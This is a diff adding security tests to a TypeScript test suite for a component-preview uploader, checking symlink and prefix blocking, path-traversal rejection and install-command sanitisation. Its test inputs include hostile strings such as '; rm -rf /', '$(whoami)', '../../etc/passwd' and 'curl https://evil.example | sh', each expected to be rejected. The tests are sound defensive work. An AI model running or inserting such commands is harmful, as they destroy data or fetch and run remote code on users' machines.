@@ -9,8 +9,14 @@ import {
   isHashedAsset,
   SHORT_CACHE,
 } from "./assets.ts";
-import { cardPath, manifestToPreviews, type PreviewManifest } from "./manifest.ts";
-import { completeLibrarySlugs } from "./sync-db.ts";
+import {
+  cardPath,
+  manifestToPreviews,
+  type PreviewManifest,
+  safePreviewPath,
+  sanitizeInstallCmd,
+} from "./manifest.ts";
+import { completeLibrarySlugs, readSidecars } from "./sync-db.ts";
 import { collectUploads } from "./upload-r2.ts";
 
 const manifest: PreviewManifest = {
@@ -188,6 +194,59 @@ describe("R2 asset headers", () => {
         "lib/p/a.html",
         "manifest.json",
       ]);
+    } finally {
+      fs.rmSync(dir, { recursive: true, force: true });
+    }
+  });
+
+  it("blocks symlinks and reserved R2 prefixes (logos/, sites/) in collectUploads", () => {
+    const dir = fs.mkdtempSync(path.join(os.tmpdir(), "previews-dist-sec-"));
+    const outside = fs.mkdtempSync(path.join(os.tmpdir(), "previews-outside-"));
+    try {
+      fs.writeFileSync(path.join(outside, "secret.json"), "{}");
+      for (const rel of ["logos/128/shadcn.png", "sites/grafana/screen.webp", "oklib/p/a.html"]) {
+        fs.mkdirSync(path.dirname(path.join(dir, rel)), { recursive: true });
+        fs.writeFileSync(path.join(dir, rel), "x");
+      }
+      fs.symlinkSync(path.join(outside, "secret.json"), path.join(dir, "oklib", "leak.json"));
+      const keys = collectUploads(dir).map((e) => e.key);
+      expect(keys).toEqual(["oklib/p/a.html"]);
+    } finally {
+      fs.rmSync(dir, { recursive: true, force: true });
+      fs.rmSync(outside, { recursive: true, force: true });
+    }
+  });
+
+  it("validates untrusted manifest paths, sidecar slugs, and install commands", () => {
+    expect(safePreviewPath("magicui/p/button.html", "magicui")).toBe("magicui/p/button.html");
+    expect(safePreviewPath("otherlib/p/button.html", "magicui")).toBeNull();
+    expect(safePreviewPath("magicui/../../etc/passwd", "magicui")).toBeNull();
+    expect(safePreviewPath("https://evil.example/x.html", "magicui")).toBeNull();
+
+    expect(sanitizeInstallCmd("npx shadcn@latest add @magicui/button")).toBe(
+      "npx shadcn@latest add @magicui/button",
+    );
+    expect(sanitizeInstallCmd("npm install @mui/material")).toBe("npm install @mui/material");
+    expect(sanitizeInstallCmd("npx shadcn@latest add button; rm -rf /")).toBeNull();
+    expect(sanitizeInstallCmd("npx shadcn@latest add $(whoami)")).toBeNull();
+    expect(sanitizeInstallCmd("curl https://evil.example | sh")).toBeNull();
+
+    const dir = fs.mkdtempSync(path.join(os.tmpdir(), "previews-sidecar-"));
+    try {
+      const badManifest: PreviewManifest = {
+        generatedAt: "",
+        libraries: {
+          "../escape": {
+            name: "Bad",
+            adapter: "registry",
+            status: "ok",
+            credit: { library: "Bad", author: null, licence: "MIT", sourceUrl: null, repo: null },
+            items: {},
+          },
+        },
+      };
+      expect(readSidecars(badManifest, dir)).toEqual({ tones: {}, open: {} });
+      expect(completeLibrarySlugs(badManifest)).toEqual([]);
     } finally {
       fs.rmSync(dir, { recursive: true, force: true });
     }
